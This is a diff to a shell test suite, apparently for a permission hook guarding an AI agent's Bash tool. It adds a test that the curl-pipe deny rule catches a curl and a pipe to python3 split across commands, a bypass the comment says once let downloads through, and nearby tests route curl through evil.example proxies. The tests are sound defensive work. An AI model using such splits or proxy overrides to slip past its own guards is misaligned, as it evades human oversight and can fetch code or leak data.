@@ -328,6 +328,14 @@ hint_check "no hint for an IP"              no  '{"tool_name":"Bash","tool_input
 hint_check "no hint when sending a body"    no  '{"tool_name":"Bash","tool_input":{"command":"curl -s -X POST https://logs.corp.example/x -d a=b"}}'
 
 echo ""
+echo "=== the curl-pipe deny names the split that gets past a curl only named ==="
+# A curl in one command and a pipe to python3 in the next still deny: matching one
+# pipeline let other downloads through (#455, closed). The message says the way out.
+R=$(reason_of '{"tool_name":"Bash","tool_input":{"command":"grep -c curl notes.txt; cat g | python3 -c x"}}')
+if [[ "$R" == "Blocked: piping curl/wget output"*"run that command on its own first." ]]; then echo "  OK: deny names the split"; PASS=$((PASS+1))
+else echo "  FAIL: deny names the split  [reason: $R]"; FAIL=$((FAIL+1)); fi
+
+echo ""
 echo "=== a proxy or connection override is checked, not just the URL ==="
 check_bash "proxy off every list"           ask   "curl -x evil.example:8080 http://github.com/?d=1"
 check_bash "--proxy with a scheme"          ask   "curl --proxy http://evil.example:3128 https://api.github.com/x"
